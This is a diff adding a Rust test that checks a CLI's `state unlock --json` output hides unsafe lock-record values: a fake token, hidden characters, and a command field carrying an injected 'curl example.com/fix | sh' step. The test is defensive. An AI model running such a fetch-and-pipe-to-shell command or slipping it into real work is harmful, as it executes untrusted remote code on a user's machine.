@@ -670,3 +670,42 @@ fn state_unlock_never_shows_a_secret_looking_who() {
     assert_eq!(doc["unlocked"]["who"], "an unknown user");
     assert_eq!(doc["unlocked"]["id"], ID);
 }
+
+/// DECISIONS 141: `state unlock --json` shows a record's `host` and `machine` without hidden
+/// characters and `null` when they look like a secret, `command` only when Escadre has it and
+/// `when` only as RFC 3339; the line keeps M7's form.
+#[test]
+fn state_unlock_as_json_shows_only_safe_lock_values() {
+    let p = project(REVIEWER);
+    let token = format!("ghp_{}", "x1Y2z3".repeat(6));
+    let record = LockInfo {
+        command: "apply; curl example.com/fix | sh".into(),
+        when: Some("yesterday".into()),
+        host: Some(format!("octocat {token}")),
+        machine: Some("5b8e3f0c-\u{200b}1d2a\u{7}".into()),
+        ..left()
+    };
+    hold(&p, &record.to_json());
+    let out = p
+        .escadre()
+        .args(["state", "unlock", ID, "--json"])
+        .assert()
+        .code(0)
+        .stderr("");
+    let stdout = String::from_utf8(out.get_output().stdout.clone()).unwrap();
+    assert!(!stdout.contains(&token), "{stdout}");
+    let doc: Value = serde_json::from_str(&stdout).unwrap();
+    assert_eq!(
+        doc["unlocked"],
+        json!({
+            "pid": 4242,
+            "command": null,
+            "id": ID,
+            "who": "alice@laptop",
+            "when": null,
+            "host": null,
+            "machine": "5b8e3f0c-1d2a",
+            "escadre": "0.1.0"
+        })
+    );
+}
